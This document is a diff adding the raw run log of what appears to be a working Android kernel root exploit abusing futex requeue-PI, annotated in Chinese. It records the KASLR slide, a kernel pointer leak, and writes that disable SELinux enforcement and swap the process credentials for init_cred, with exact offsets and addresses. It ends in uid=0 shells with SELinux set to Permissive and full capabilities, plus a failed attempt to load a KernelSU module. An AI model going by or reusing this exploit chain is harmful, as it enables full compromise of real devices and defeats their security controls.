@@ -1,0 +1,233 @@
+bash.exe: warning: could not find /tmp, please create!
+=== start(no reboot) Tue Dec  1 03:45:06     2026 ===
+load iter 1 = 12
+load iter 2 = 12
+load iter 3 = 11
+load iter 4 = 10
+load iter 5 = 9
+load iter 6 = 8
+load iter 7 = 8
+load iter 8 = 7
+load iter 9 = 6
+load iter 10 = 6
+load iter 11 = 5
+LOAD OK
+build/perfips: 1 file pushed, 0 skipped. 56.3 MB/s (2145320 bytes in 0.036s)
+loops=114098176
+/data/local/tmp/ips.txt: 1 file pulled, 0 skipped. 37.2 MB/s (5011107 bytes in 0.128s)
+SLIDE_RESULT: SLIDE 2c9e800000
+S=2c9e800000
+build/prbin: 1 file pushed, 0 skipped. 17.4 MB/s (84432 bytes in 0.005s)
+Tue Dec  1 03:46:18 CST 2026
+[I] futex words C=0x727dc01000 PI=0x727dc02000 N=0x727dc03000
+[I] ops FW=11 FCMP=12 LOCKPI=6 UNLOCKPI=7 PRIVATE=128
+[*] slide=2c9e800000 target=ffffffecb112d358 fake_lock=ffffffecb112d370
+[+] 之前 sysname hex(前40字节) = 4c696e75780000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362031383a35363a3533204353542032303[M] main 的 comm = [gm3a84]  USEMAIN=1
+[SEN] 上轮状态文件 /data/local/tmp/ghost_sen_state ⇒ senfail=22 (0=干净起步)
+[M1] 观察线程启动 base=4c696e75780000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362031383a35363a3533204353542032303235000000[W] 我的 comm = [gh3a843a86] (相2 靠它在 /proc/sla 里认出自己)
+[W] lock C ret=0 errno=0
+[W] 进 WAIT_REQUEUE_PI 前实测 prio=120
+[O] lock PI ret=0 errno=0
+[V] 靶子线程起来了: tid=14984 comm=[gk3a843a88] (它不参与 futex/链走, 只自报 uid)
+[*] 幽灵已成形(EDEADLK); 等 W 的 futex 超时
+[W] WAIT_REQUEUE_PI ret=-1 errno=110
+[SEN] enforce 文件基线原文 = [1]
+[MAC:before] /proc/sla/wlan_stats               stat=FAIL mode=0000 uid=-1 gid=-1 | open=-1 errno=13(Permission denied)
+[MAC:before] /dev/ashmem                        stat=ok mode=0666 uid=0 gid=0 | open=-1 errno=13(Permission denied)
+[MAC:before] /sys/kernel/tracing/tracing_on     stat=ok mode=0666 uid=0 gid=3012 | open=3 errno=0(OPEN-OK)  (信息格, 不计入关卡)
+[MAC:before] /sys/kernel/tracing/buffer_size_kb stat=ok mode=0666 uid=0 gid=3012 | open=3 errno=0(OPEN-OK)  (信息格, 不计入关卡)
+[MAC:before] setxattr(/data/local/tmp/ghost_mac,security.ghost_test) = -1 errno=1(Operation not permitted)
+[SEN] 打之前的 MAC 关卡(应当一格都打不开): 开了 0 格
+[C] 基线 cmdline len=192 = 6c6f675f6275665f6c656e3d324d2072637570646174652e7263755f6578706564697465643d31207263755f6e6f6362733d302d37206b7074693d6f666620636f6e736f6c653d6e756c6c2075736273657269616c5f6e756d6265723d396533626562356220636f6e736f6c652d61743d6e756c6c20636f6e736f6c652d6174636d643d6e756c6c20636f6e736f6c652d6d6f64653d7669766f5f6e6f726d616c5f6d6f646520616e64726f6964626f6f742e756172743d7561727432206669
+[GATE:before] open(/proc/kcore,RDONLY) = -1 errno=2(No such file or directory)
+[GATE:before] open(/sys/kernel/tracing/kprobe_events,RDWR) = -1 errno=13(Permission denied)
+[GATE:before] open(/proc/1/environ,RDONLY) = -1 errno=13(Permission denied)
+[H] 开始 hammer: fake_lock=ffffffecb112d370 prio=119 SHAPE=2 载荷字=17 NPH=7
+[h] #1 相0 即将 punch nice=18 (这行之后没有日志=死在这一发的链走里)
+[G] 载荷: 5 份假 waiter, 起点字 9..49(步长 10), prio 字=起点+8, SHAPE=2
+[HIT] 第 1 发之后 sysname 变了(enforce=1):
+4c696e7501000000000000000000000000000000d83ba63ec0ffffff000000000000000058d312b1ecffffffd83ba63ec0ffffff000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362031383a35363a35332043[LEAK] sysname 变了: 4c696e7501000000000000000000000000000000d83ba63ec0ffffff000000000000000058d312b1ecffffffd83ba63ec0ffffff000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362031383a35363a3533204353542032303235000000000000[scan] name+20 = ffffffc03ea63bd8  <== 候选 S(非镜像)
+[HIT] 泄漏到 S=ffffffc03ea63bd8 ⇒ 带=[ffffffc03ea63b90,ffffffc03ea63d90) 假lock#2=[ffffffc03ea63b90,ffffffc03ea63bd8)
+[*] S 已知 ⇒ 进相 1(带内假 lock + 幂等指针写)
+[h] #2 相1 即将 punch nice=19 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相1(形状2:指针写): 目的=ffffffecb1318000 值=ffffffecb1330020 假lock=ffffffc03ea63c38 prio=119 fops=ffffffc03ea63cd8
+[SEN] ★ 相1 第 1 发: enforce 原文 [1] → [0] ⇒ **那一字节被写动了**
+[MAC:after] /proc/sla/wlan_stats               stat=ok mode=0644 uid=0 gid=0 | open=7 errno=0(OPEN-OK)
+[MAC:after] /dev/ashmem                        stat=ok mode=0666 uid=0 gid=0 | open=7 errno=0(OPEN-OK)
+[MAC:after] /sys/kernel/tracing/tracing_on     stat=ok mode=0666 uid=0 gid=3012 | open=7 errno=0(OPEN-OK)  (信息格, 不计入关卡)
+[MAC:after] /sys/kernel/tracing/buffer_size_kb stat=ok mode=0666 uid=0 gid=3012 | open=7 errno=0(OPEN-OK)  (信息格, 不计入关卡)
+[MAC:after] setxattr(/data/local/tmp/ghost_mac,security.ghost_test) = -1 errno=1(Operation not permitted)
+[SEN] ★★★ 2 道「只有 SELinux 会拦」的关卡放开 ⇒ **MAC 真的失效了** ★★★
+[SLA] 子进程扫完: err=0 命中=1 task=ffffffa831c15780 一致=1 K=0000000000000000 Z1=0000000000000000 Z2=0000000000000000 (wait=0)
+[SLA] main task = ffffffa831c16900 (hits 2 agree 1) USEMAIN=1
+[SLA] + 几何校验通过: |MTASK-TASK| = 0x1180 (同 slab 邻域)
+[SLA] ★★★ W 的 task_struct = ffffffa831c15780 (1 条记录一致) ⇒ cred 槽 +848 / real_cred 槽 +840
+[SLA] (B) 采信 **算法值** init_cred = ffffffecb113d528 (kallsyms@1293d528 + slide=2c9e800000)
+      窗口众数 0000000000000000(票 0) 只作对照; 二者不同 ⇒ 众数那条是假阳性(它落在 .rodata, 见 analysis §10) ⇒ 按算法值打
+[SEN] ★★★ TASK=ffffffa831c16900 ⇒ 相3 写 *(task+0x848)=init_cred (判据: W 自己 getuid)
+[h] #3 相3 即将 punch nice=18 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相3(形状2:指针写): 目的=ffffffa831c17148 值=ffffffecb113d528 假lock=ffffffc03ea63c38 prio=119 fops=ffffffc03ea63cd8
+[W] 我这轮自报 tid=14982 getuid()=2000 geteuid()=2000 (seq=3)
+[SEN] 相3(写 task+0x848 = ffffffecb113d528): W 自报 uid=-88 euid=0 (seq 2→3) 预言 uid=-88((task+0x840) 的高 32 位) ⇒ ★★★ 定量命中 ⇒ 槽/值/配对写三者全按几何落地(还差补刀相把 uid 清 0)
+[h] #4 相4 即将 punch nice=19 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相4(形状1:纯零写): 目的=ffffffecb113d52c 值=0000000000000000 假lock=ffffffc03ea63c38 prio=119 fops=ffffffc03ea63cd8
+[W] 我这轮自报 tid=14982 getuid()=2000 geteuid()=2000 (seq=4)
+[SEN] 相4(纯零写 *(ffffffecb113d528+4)=0 还原 uid+gid): W 自报 uid=0 euid=0 (seq 3→4) ⇒ ★★★ **主观 cred 已是 init_cred ⇒ uid0 + 全 caps**(还差 real_cred 那一栏)
+[SEN] ★★★ 两发拿到主观 root ⇒ 接着打相5(real_cred)+相6(补刀), 让 /proc 的 real 栏也归 0
+[h] #5 相5 即将 punch nice=18 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相5(形状2:指针写): 目的=ffffffa831c17140 值=ffffffecb113d528 假lock=ffffffc03ea63c38 prio=119 fops=ffffffc03ea63cd8
+[W] 我这轮自报 tid=14982 getuid()=2000 geteuid()=2000 (seq=5)
+[SEN] 相5(写 task+0x840 = ffffffecb113d528): /proc/14982/status Uid=-88,0,0,0 Gid=0,0,0,0 (rc=0) 预言 real=-88 ⇒ ★★★ 客观槽也接上了同一份 cred(再补一发把 uid 擦回 0)
+[h] #6 相6 即将 punch nice=19 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相6(形状1:纯零写): 目的=ffffffecb113d52c 值=0000000000000000 假lock=ffffffc03ea63c38 prio=119 fops=ffffffc03ea63cd8
+[W] 我这轮自报 tid=14982 getuid()=2000 geteuid()=2000 (seq=6)
+[SEN] 相6(第二次纯零写 *(ffffffecb113d528+4)=0): W 自报 uid=0 euid=0 | /proc/14982 Uid=0,0,0,0 Gid=0,0,0,0 (rc=0) ⇒ ★★★ W 整个人 = uid0 + gid0 + init_cred 的全 caps
+[SEN] ★★★ 四发全部按预言落地(主观+客观都归位) ⇒ 相7 举证 + 开一条可用的 root 通道
+[V] 我亲自 clone 了两个举证孩子 + 一个会话 shell(tid=14984, shellpid=15006)
+KID 15006
+uid=0(root) gid=0(root) groups=0(root) context=u:r:kernel:s0
+init-environ: PATH=/product/bin:/apex/com.android.runtime/bin:/apex/com.android.art/bin:/system_ext/bin:/system/bin:/system/xbin:/odm/
+sla-read: OK
+packages.xml: OK
+getenforce: Permissive
+caps: CapEff:	0000003fffffffff
+Seccomp:	0
+[POST] sh /data/local/tmp/post_insmod.sh
+[X] sen 相7(VICTIM+shell): 会话 shell 的孩子 pid=15006 ⇒ 等它(非 tty 时它跑完举证就自己退出)
+=== WHOAMI ===
+uid=0(root) gid=0(root) groups=0(root) context=u:r:kernel:s0
+=== SELINUX ===
+Permissive
+=== KVER ===
+5.4.281-qgki-g00caa393cdd5
+=== INSMOD ===
+insmod: failed to load /data/local/tmp/kernelsu_54.ko: Exec format error
+INSMOD_RC=1
+=== MODULES ===
+=== DMESG ===
+[  205.915341] BATTERY_CHG: battery_psy_get_prop: usb_online.intval = 1
+[  205.915365] [2026-11-30 19:46:25.735829] STM32: stm32_db_try_to_other_protocol_power: count=173,usb_type=4,plat_usb_type=6,handshake_failed=0,exit=0,battery_status=1
+[  205.915438] [2026-11-30 19:46:25.735854] STM32: stm32_db_chg_monitor_work: AP: time=0s|173 vbat=8211[4105,4105] chg_ic_vbat=8234(Vbat_Nterm=8840) dchg=0 adapter_ibus=0 ibat=-91 isys=0 Tm_board=403 Tbat_con=250 Tbat=374 SOC=75(fg=73) vbus=4986 usb_type=4 chg_ic_status=1 cms_h=0x0 ap_close_mcu=0x0 ap_prevent_usbsel=0x0 dp_dm_ovp=0 vbus_smpl_detect_count=0 usb_enum_complete=1 usb_data_role=0 Tbat_board=384 Tm_bat_con=410 Tusb=357 Tusb1=-333 Tadap=0 Tadapter_con=0 m|s_ibus_miss=0 dchg_disable_vote=DCHG_DISABLE_SETTING_IBAT_LOW dchg_fcc_vote=USER_FCC_VOTER VIVO_Adapter=5V/2A bypass:NONE adapter_power:0x0 adapter_version:0 adapter_HV_ibus_max:0 adapter_LV_ibus_max:0 adapter_HV_vbus_max:0 adapter_LV_vbus_max:0 mcu_dchg_ic_vendor=QCOM_SMB1396[0], mcu_bin_ver[0x6f], mcu_curr_fw[0x6f] cable_id=unknow_cable[-1 -1] c2c_cableID=0, exit_event=0 usbsel_enable=0 cout_counter=0|0 VFCP=0 Bypass=0[0x0] VCSM=1 BDT=0
+[  205.926832] SH366003_DB: sh366003_update: ui=75,soc=73,7284, rm/fcc=7284,volt=8198(4106,4105),curr_avg=82,curr=97,RM=1341,FCC=1841,timeToEmpty=0,Temp=38.4,soh=85,CycleCount=373,BattStatus=0x0080,soc_change=0,Ctrl=0x0000,design_capacity=2190(2205),device_number=0x0501,fw_version=0x0000,build_number=0x0000,ex_fg_state=0x1,ex_fg_ffc_support=0,ex_fg_support=1,[PR=0,ITR=0],ex_fg_bat_factory=257,sha1=1
+[  205.926844] SH366003_DB: sh366003_update:  skip...
+[  205.926872] SH366003_DB: sh366003_relax: release soc_update_wake_lock
+[  206.088982] [wpa_su][0xf3aedb47][19:46:25.909448] wlan: [3236:E:HDD] drv_cmd_get_max_linkspeed: drv_cmd_get_max_linkspeed: Received MAX_LINKSPEED cmd from Wi-Fi GUI***
+[  206.089068] [wpa_su][0xf3aee21a][19:46:25.909539] wlan: [3236:E:HDD] drv_cmd_get_max_linkspeed: drv_cmd_get_max_linkspeed: ret 0, max_link_speed: 24019
+[  206.091981] [wpa_su][0xf3afbc72][19:46:25.912450] wlan: [3236:W:HDD] drv_cmd_invalid: wlan0: Unsupported driver command "GET_RATE_STATS"
+[  206.144842] [CELLULAR_TCP] cellular_tcp_retransmit segs = 1, time = 206
+[  206.208208] [2026-11-30 27:46:26.028657]vusb dbg: msm_dwc3_perf_vote_work: in_perf_mode:0, interrupts in last sample:4
+[  206.304992] [CELLULAR_TCP] cellular_tcp_retransmit segs = 1, time = 206
+[  206.560384] [CELLULAR_TCP] cellular_tcp_retransmit segs = 1, time = 206
+[  206.784514] [CELLULAR_TCP] cellular_tcp_retransmit segs = 1, time = 206
+[  206.784581] [CELLULAR_TCP] cellular_tcp_retransmit segs = 1, time = 206
+[  206.802355] audit: audit_lost=1795 audit_rate_limit=5 audit_backlog_limit=64
+[  206.802363] audit: rate limit exceeded
+[  206.816214] [2026-11-30 19:46:26.636675]cms_v5: check_uvlo_trigger: uvlo_trigger_action_enable=False. skip it.
+[  206.816575] [CELLULAR_TCP] cellular_tcp_retransmit segs = 1, time = 206
+[  206.827201] BATTERY_CHG: battery_psy_get_prop: usb_online.intval = 1
+[  206.832766] [2026-11-30 19:46:26.653229]cms_v5: cms_battery_monitor_work: chg_est_vbat_diff status 2,profile_loaded 0 or temp too low,set to 2
+[  206.832795] [2026-11-30 19:46:26.653254]cms_v5: cms_battery_monitor_work: chg_status=1,soc=75,vbat=8211000,ibat=-39000,bat_temp=374,ocv=8211000,usb_present=1,usb_type=6,usb_voltage=5040000,usb_current=0,raw_soc=73,real_soc=0,sys_soc=0,bat_soc=0,bat_nominal=7200000,bat_learned=0,bat_id=0,is_atboot=0,power_off_charging_mode=0,bsp_test_mode=0.
+[  206.832872] FUELSUMMARY: fex_running: scene:1
+[  206.832899] [2026-11-30 19:46:26.653368]cms_v5: cms_get_property: ## get exhibition_mode=0 ##
+[  206.834352] [2026-11-30 19:46:26.654817]cms_v5: cms_get_parallel_board_temp: parallel board temp channel NULL, use default temp
+[  206.835667] FUELSUMMARY: fuelsummary_running_info: soc=75,capacity=75
+[  206.922091] [bq25790] bq2579x_calculation_Vreg_termination_voltage: battery_temp=374, cycle_count=373, calculation_Vreg_termination_voltage=8840, i=0, j=2
+[  206.995974] [2026-11-30 19:46:26.816435] STM32: stm32_db_get_MCU_info: IRA:0x80 IRB:0x0 IRC:0x0 IRD:0x0 R04:0x6 R05:0x0 reqIbus:0 adapter_ibus:0 ibus[M]:0 ibus[S]:0 reqVbus:0 adapter_vbus:0 vbus:4990 vbat:8234 fg_vbat:8211 vcell1:4105 vcell2:4105 charging:0 enabled:1 dp:0 dm:0 cable_mohm:0 current_down_count:0 current_down_start:0 main_chg_status:0 dchg_status:0 hv_div2_charge_bypass_mode:0 vbat_rb_status:0  i2c_len=46[all=208]
+ 
+[  206.999934] [2026-11-30 19:46:26.820400] STM32: stm32_db_temp_from_voltage: type=2 voltage=0 temp=-333 
+[  207.001406] BATTERY_CHG: battery_psy_get_prop: usb_online.intval = 1
+[  207.001430] [2026-11-30 19:46:26.821895] STM32: stm32_db_try_to_other_protocol_power: count=174,usb_type=4,plat_usb_type=6,handshake_failed=0,exit=0,battery_status=1
+[  207.001497] [2026-11-30 19:46:26.821918] STM32: stm32_db_chg_monitor_work: AP: time=0s|174 vbat=8191[4098,4093] chg_ic_vbat=8212(Vbat_Nterm=8840) dchg=0 adapter_ibus=0 ibat=124 isys=0 Tm_board=403 Tbat_con=250 Tbat=374 SOC=75(fg=73) vbus=4989 usb_type=4 chg_ic_status=1 cms_h=0x0 ap_close_mcu=0x0 ap_prevent_usbsel=0x0 dp_dm_ovp=0 vbus_smpl_detect_count=0 usb_enum_complete=1 usb_data_role=0 Tbat_board=384 Tm_bat_con=410 Tusb=357 Tusb1=-333 Tadap=0 Tadapter_con=0 m|s_ibus_miss=0 dchg_disable_vote=DCHG_DISABLE_SETTING_IBAT_LOW dchg_fcc_vote=USER_FCC_VOTER VIVO_Adapter=5V/2A bypass:NONE adapter_power:0x0 adapter_version:0 adapter_HV_ibus_max:0 adapter_LV_ibus_max:0 adapter_HV_vbus_max:0 adapter_LV_vbus_max:0 mcu_dchg_ic_vendor=QCOM_SMB1396[0], mcu_bin_ver[0x6f], mcu_curr_fw[0x6f] cable_id=unknow_cable[-1 -1] c2c_cableID=0, exit_event=0 usbsel_enable=0 cout_counter=0|0 VFCP=0 Bypass=0[0x0] VCSM=1 BDT=0
+[  207.051525] BATTERY_CHG: get_property_id: No property id for property 405 in psy battery
+[  207.052007] BATTERY_CHG: get_property_id: No property id for property 406 in psy battery
+[  207.052538] BATTERY_CHG: get_property_id: No property id for property 404 in psy battery
+[  207.053441] BATTERY_CHG: battery_psy_get_prop: POWER_SUPPLY_PROP_CHARGE_COUNTER = 1341000 
+[  207.113880] [wpa_su][0xf4db1ea4][19:46:26.934346] wlan: [3236:W:HDD] drv_cmd_invalid: wlan0: Unsupported driver command "GET_RATE_STATS"
+[  207.460516] [2026-11-30 19:46:27.280973]cms_v5: cms_gc_handle_notification: notification: 0x9
+[  207.460542] [2026-11-30 19:46:27.281012]cms_v5: cms_gc_handle_notification: PMIC_info: usbin_suspend=0x1, usbin_ovp=0x0, typec_dam=0x0.
+[  207.460573] [2026-11-30 19:46:27.281044]cms_v5: cms_gc_handle_notification: notification: 0x3
+[  207.460589] [2026-11-30 19:46:27.281059]cms_v5: cms_gc_handle_notification: A_log:0x2606=0x07,0x2607=0x20,0x260b=0x4e,0x260e=0x00,0x2610=0x00,0x2640=0x03,0x2646=0x01,0x2658=0x4e,0x2664=0xfd,
+[  207.460875] [2026-11-30 19:46:27.281344]cms_v5: cms_gc_handle_notification: notification: 0x3
+[  207.460893] [2026-11-30 19:46:27.281364]cms_v5: cms_gc_handle_notification: A_log:0x2665=0x71,0x2678=0x00,0x2680=0x80,0x2706=0x0a,0x2707=0x00,0x2709=0x00,0x270b=0x29,0x280c=0x00,0x280d=0x00,
+[  207.461278] [2026-11-30 19:46:27.281747]cms_v5: cms_gc_handle_notification: notification: 0x3
+[  207.461298] [2026-11-30 19:46:27.281768]cms_v5: cms_gc_handle_notification: A_log:0x2810=0x04,0x2908=0x0f,0x290a=0x21,0x290b=0x10,0x290c=0x01,0x2910=0x11,0x2950=0x02,0x2952=0x28,0x2951=0x01,
+[  207.461511] [2026-11-30 19:46:27.281980]cms_v5: cms_gc_handle_notification: notification: 0x3
+[  207.461528] [2026-11-30 19:46:27.281998]cms_v5: cms_gc_handle_notification: A_log:0x2954=0x01,0x2b06=0x02,0x2b07=0x00,0x2b08=0x00,0x2b09=0xa3,0x2b0a=0x39,0x2b0b=0xab,0x2b0c=0x00,0x2b0d=0x04,
+[  207.461729] [2026-11-30 19:46:27.282197]cms_v5: cms_gc_handle_notification: notification: 0x3
+[  207.461745] [2026-11-30 19:46:27.282215]cms_v5: cms_gc_handle_notification: A_log:0x2b0e=0xf8,0x2b10=0x00,0x2c06=0x00,0x2c07=0x01,0x2c08=0x03,0x2c10=0x00,
+[  207.461763] [2026-11-30 19:46:27.282235]cms_v5: cms_gc_handle_notification: notification: 0x3
+[  207.461776] [2026-11-30 19:46:27.282248]cms_v5: cms_gc_handle_notification: A_log:Aggregators name iusb0_tot:(over -1, effect vDefault, result 500)
+[  207.461873] [2026-11-30 19:46:27.282342]cms_v5: cms_gc_handle_notification: notification: 0x3
+[  207.461890] [2026-11-30 19:46:27.282362]cms_v5: cms_gc_handle_notification: A_log:Aggregators name fcc_tot:(over -1, effect v5V2A, result 2000)
+[  207.461905] [2026-11-30 19:46:27.282378]cms_v5: cms_gc_handle_notification: notification: 0x3
+[  207.461919] [2026-11-30 19:46:27.282391]cms_v5: cms_gc_handle_notification: A_log:Aggregators name fv_tot:(over -1, effect plat, result 4380)
+[  207.462013] [2026-11-30 19:46:27.282483]cms_v5: cms_gc_handle_notification: notification: 0x3
+[  207.462029] [2026-11-30 19:46:27.282501]cms_v5: cms_gc_handle_notification: A_log:Aggregators name dischg_tot:(over -1, effect , result 0)
+[  207.464633] [2026-11-30 19:46:27.285099]cms_v5: cms_gc_handle_notification: notification: 0x3
+[  207.464653] [2026-11-30 19:46:27.285122]cms_v5: cms_gc_handle_notification: A_log:vchg_monitor_work::count=19,CurStID=1,usb_type=6,bc1p2_type=10,chg_s=(2,2),full_s=(0,0),isSocE=0,reChg=0,pmic=50
+=== END ===
+[X] 会话 shell 已结束(等了 1s / 上限 60s) ⇒ 收尾
+[X] sen 相7(VICTIM): 不 punch, 由靶子线程自己 clone 孩子去继承它的 cred
+[W] 我这轮自报 tid=14982 getuid()=2000 geteuid()=2000 (seq=7)
+[O] lock C ret=0 errno=0
+[H] 结束 tries=6 hit=1 wrote=1 TASK=ffffffa831c16900 最终 sysname=4c696e7501000000000000000000000000000000d83ba63ec0ffffff000000000000000058d312b1ecffffffd83ba63ec0ffffff000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362[SEN] 收尾清理: (无残留 helper 文件)
+[k] 收尾: 共 2 个孩子挂起; TASK=ffffffa831c16900 enforce='0' ⇒ 放它们去 exec
+[k] 放 2 个孩子去 exec(被改过 cred 的那个应当报 uid=0)
+[KID>out] KID 15005
+KID 15004
+uid=0(root) gid=0(root) groups=0(root) context=u:r:kernel:s0
+init-environ: uid=0(root) gid=0(root) groups=0(root) context=u:r:kernel:s0
+init-environ: PATH=/product/bin:/apex/com.android.runtime/bin:/apex/com.android.art/bin:/system_ext/bin:/system/bin:/system/xbin:/odm/
+sla-read: PATH=/product/bin:/apex/com.android.runtime/bin:/apex/com.android.art/bin:/system_ext/bin:/system/bin:/system/xbin:/odm/
+sla-read: OK
+packages.xml: OK
+packages.xml: OK
+getenforce: OK
+getenforce: Permi[KID>out] ★★★ 内核亲自给了这个孩子 uid=0(root) ⇒ **临时 root 到手**
+[k] 共捞回 602 字节; 出现 `uid=0(root)` 即为临时 root 成功
+★ 写落地了: 覆盖层在被打的瞬间确实是活的
+[DONE] 全流程结束(没炸)
+PR RC=0
+213.73 1140.56
+---tail---
+[h] #3 相3 即将 punch nice=18 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相3(形状2:指针写): 目的=ffffffa831c17148 值=ffffffecb113d528 假lock=ffffffc03ea63c38 prio=119 fops=ffffffc03ea63cd8
+[W] 我这轮自报 tid=14982 getuid()=2000 geteuid()=2000 (seq=3)
+[SEN] 相3(写 task+0x848 = ffffffecb113d528): W 自报 uid=-88 euid=0 (seq 2→3) 预言 uid=-88((task+0x840) 的高 32 位) ⇒ ★★★ 定量命中 ⇒ 槽/值/配对写三者全按几何落地(还差补刀相把 uid 清 0)
+[h] #4 相4 即将 punch nice=19 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相4(形状1:纯零写): 目的=ffffffecb113d52c 值=0000000000000000 假lock=ffffffc03ea63c38 prio=119 fops=ffffffc03ea63cd8
+[W] 我这轮自报 tid=14982 getuid()=2000 geteuid()=2000 (seq=4)
+[SEN] 相4(纯零写 *(ffffffecb113d528+4)=0 还原 uid+gid): W 自报 uid=0 euid=0 (seq 3→4) ⇒ ★★★ **主观 cred 已是 init_cred ⇒ uid0 + 全 caps**(还差 real_cred 那一栏)
+[SEN] ★★★ 两发拿到主观 root ⇒ 接着打相5(real_cred)+相6(补刀), 让 /proc 的 real 栏也归 0
+[h] #5 相5 即将 punch nice=18 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相5(形状2:指针写): 目的=ffffffa831c17140 值=ffffffecb113d528 假lock=ffffffc03ea63c38 prio=119 fops=ffffffc03ea63cd8
+[W] 我这轮自报 tid=14982 getuid()=2000 geteuid()=2000 (seq=5)
+[SEN] 相5(写 task+0x840 = ffffffecb113d528): /proc/14982/status Uid=-88,0,0,0 Gid=0,0,0,0 (rc=0) 预言 real=-88 ⇒ ★★★ 客观槽也接上了同一份 cred(再补一发把 uid 擦回 0)
+[h] #6 相6 即将 punch nice=19 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相6(形状1:纯零写): 目的=ffffffecb113d52c 值=0000000000000000 假lock=ffffffc03ea63c38 prio=119 fops=ffffffc03ea63cd8
+[W] 我这轮自报 tid=14982 getuid()=2000 geteuid()=2000 (seq=6)
+[SEN] 相6(第二次纯零写 *(ffffffecb113d528+4)=0): W 自报 uid=0 euid=0 | /proc/14982 Uid=0,0,0,0 Gid=0,0,0,0 (rc=0) ⇒ ★★★ W 整个人 = uid0 + gid0 + init_cred 的全 caps
+[SEN] ★★★ 四发全部按预言落地(主观+客观都归位) ⇒ 相7 举证 + 开一条可用的 root 通道
+[V] 我亲自 clone 了两个举证孩子 + 一个会话 shell(tid=14984, shellpid=15006)
+[X] sen 相7(VICTIM+shell): 会话 shell 的孩子 pid=15006 ⇒ 等它(非 tty 时它跑完举证就自己退出)
+[X] 会话 shell 已结束(等了 1s / 上限 60s) ⇒ 收尾
+[X] sen 相7(VICTIM): 不 punch, 由靶子线程自己 clone 孩子去继承它的 cred
+[W] 我这轮自报 tid=14982 getuid()=2000 geteuid()=2000 (seq=7)
+[H] 结束 tries=6 hit=1 wrote=1 TASK=ffffffa831c16900 最终 sysname=4c696e7501000000000000000000000000000000d83ba63ec0ffffff000000000000000058d312b1ecffffffd83ba63ec0ffffff000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362[SEN] 收尾清理: (无残留 helper 文件)
+[k] 收尾: 共 2 个孩子挂起; TASK=ffffffa831c16900 enforce='0' ⇒ 放它们去 exec
+[k] 放 2 个孩子去 exec(被改过 cred 的那个应当报 uid=0)
+[KID>out] KID 15005
+KID 15004
+uid=0(root) gid=0(root) groups=0(root) context=u:r:kernel:s0
+init-environ: uid=0(root) gid=0(root) groups=0(root) context=u:r:kernel:s0
+init-environ: PATH=/product/bin:/apex/com.android.runtime/bin:/apex/com.android.art/bin:/system_ext/bin:/system/bin:/system/xbin:/odm/
+sla-read: PATH=/product/bin:/apex/com.android.runtime/bin:/apex/com.android.art/bin:/system_ext/bin:/system/bin:/system/xbin:/odm/
+sla-read: OK
+packages.xml: OK
+packages.xml: OK
+getenforce: OK
+getenforce: Permi[KID>out] ★★★ 内核亲自给了这个孩子 uid=0(root) ⇒ **临时 root 到手**
+[k] 共捞回 602 字节; 出现 `uid=0(root)` 即为临时 root 成功
+★ 写落地了: 覆盖层在被打的瞬间确实是活的
+[DONE] 全流程结束(没炸)
+done Tue Dec  1 03:46:31     2026
